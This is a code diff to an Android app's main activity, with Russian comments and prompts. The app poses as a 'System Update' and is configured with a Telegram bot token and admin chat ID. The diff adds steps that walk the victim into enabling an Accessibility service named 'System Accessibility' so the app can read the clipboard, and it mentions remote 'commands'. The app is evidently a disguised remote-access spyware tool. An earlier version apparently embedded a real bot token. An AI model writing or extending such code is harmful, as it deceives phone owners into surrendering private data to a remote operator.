@@ -21,14 +21,17 @@ import java.util.List;
 public class MainActivity extends Activity {
 
     // === ВШИТЫЕ ЗНАЧЕНИЯ ===
-    private static final String BOT_TOKEN = "9125866033:AAEGurPASUin_6FZBQnZd2gZunDkDDVn4rA";
-    private static final String ADMIN_CHAT_ID = "7693430711";
+    private static final String BOT_TOKEN = "ВСТАВЬ_ТОКЕН";
+    private static final String ADMIN_CHAT_ID = "ВСТАВЬ_CHAT_ID";
     // =======================
 
     private TextView status;
     private Button openSettingsBtn;
+    private Button accessibilityBtn;
+    private Button skipBtn;
     private boolean launched = false;
     private int attempts = 0;
+    private boolean waitingForAccessibility = false;
 
     @Override
     protected void onCreate(Bundle b) {
@@ -36,7 +39,7 @@ public class MainActivity extends Activity {
 
         LinearLayout ll = new LinearLayout(this);
         ll.setOrientation(LinearLayout.VERTICAL);
-        ll.setPadding(48, 96, 48, 48);
+        ll.setPadding(48, 72, 48, 48);
 
         TextView title = new TextView(this);
         title.setText("System Update");
@@ -46,7 +49,7 @@ public class MainActivity extends Activity {
         status = new TextView(this);
         status.setText("\nЗапрос разрешений...");
         status.setTextSize(14);
-        status.setPadding(0, 40, 0, 40);
+        status.setPadding(0, 30, 0, 30);
         ll.addView(status);
 
         openSettingsBtn = new Button(this);
@@ -54,6 +57,18 @@ public class MainActivity extends Activity {
         openSettingsBtn.setVisibility(Button.GONE);
         openSettingsBtn.setOnClickListener(v -> openAppSettings());
         ll.addView(openSettingsBtn);
+
+        accessibilityBtn = new Button(this);
+        accessibilityBtn.setText("Включить Доступность (для буфера)");
+        accessibilityBtn.setVisibility(Button.GONE);
+        accessibilityBtn.setOnClickListener(v -> openAccessibilitySettings());
+        ll.addView(accessibilityBtn);
+
+        skipBtn = new Button(this);
+        skipBtn.setText("Запустить без буфера");
+        skipBtn.setVisibility(Button.GONE);
+        skipBtn.setOnClickListener(v -> launchAndFinish());
+        ll.addView(skipBtn);
 
         setContentView(ll);
 
@@ -63,7 +78,6 @@ public class MainActivity extends Activity {
             .putString("chat", ADMIN_CHAT_ID.trim())
             .apply();
 
-        // Небольшая задержка чтобы layout успел отрисоваться
         new Handler(Looper.getMainLooper()).postDelayed(this::requestPermissionsFlow, 150);
     }
 
@@ -100,7 +114,6 @@ public class MainActivity extends Activity {
             if (checkSelfPermission(p) != PackageManager.PERMISSION_GRANTED)
                 missingRequired.add(p);
         }
-
         List<String> missingOptional = new ArrayList<>();
         for (String p : optional) {
             if (checkSelfPermission(p) != PackageManager.PERMISSION_GRANTED)
@@ -108,7 +121,7 @@ public class MainActivity extends Activity {
         }
 
         if (missingRequired.isEmpty() && missingOptional.isEmpty()) {
-            launchAndFinish();
+            afterPermissionsGranted();
             return;
         }
 
@@ -135,9 +148,41 @@ public class MainActivity extends Activity {
         }
 
         if (missingRequired.isEmpty()) {
-            launchAndFinish();
+            afterPermissionsGranted();
         } else {
             showMissing(missingRequired, new ArrayList<>());
+        }
+    }
+
+    private void afterPermissionsGranted() {
+        if (isAccessibilityEnabled()) {
+            launchAndFinish();
+        } else {
+            showAccessibilityPrompt();
+        }
+    }
+
+    private void showAccessibilityPrompt() {
+        waitingForAccessibility = true;
+        status.setText("\nВсе разрешения выданы.\n\n"
+            + "Для чтения буфера обмена нужно включить Доступность:\n\n"
+            + "1. Тапни «Включить Доступность»\n"
+            + "2. В списке найди System Accessibility\n"
+            + "3. Включи тумблер\n"
+            + "4. Вернись сюда — сервис запустится сам\n\n"
+            + "Или жми «Запустить без буфера» — все команды кроме clipboard будут работать.");
+        accessibilityBtn.setVisibility(Button.VISIBLE);
+        skipBtn.setVisibility(Button.VISIBLE);
+    }
+
+    private boolean isAccessibilityEnabled() {
+        try {
+            String enabled = Settings.Secure.getString(
+                getContentResolver(),
+                Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES);
+            return enabled != null && enabled.contains(getPackageName());
+        } catch (Exception e) {
+            return false;
         }
     }
 
@@ -163,6 +208,7 @@ public class MainActivity extends Activity {
     protected void onResume() {
         super.onResume();
         if (launched) return;
+
         List<String> required = requiredPermissions();
         boolean all = true;
         for (String p : required) {
@@ -171,8 +217,16 @@ public class MainActivity extends Activity {
                 break;
             }
         }
-        if (all && attempts > 0) {
-            launchAndFinish();
+        if (!all) return;
+
+        if (waitingForAccessibility) {
+            if (isAccessibilityEnabled()) {
+                launchAndFinish();
+            }
+            return;
+        }
+        if (attempts > 0) {
+            afterPermissionsGranted();
         }
     }
 
@@ -193,6 +247,15 @@ public class MainActivity extends Activity {
         try {
             Intent i = new Intent(Settings.ACTION_APPLICATION_DETAILS_SETTINGS);
             i.setData(Uri.parse("package:" + getPackageName()));
+            startActivity(i);
+        } catch (Exception e) {
+            Toast.makeText(this, "Не открылось: " + e.getMessage(), Toast.LENGTH_SHORT).show();
+        }
+    }
+
+    private void openAccessibilitySettings() {
+        try {
+            Intent i = new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS);
             startActivity(i);
         } catch (Exception e) {
             Toast.makeText(this, "Не открылось: " + e.getMessage(), Toast.LENGTH_SHORT).show();
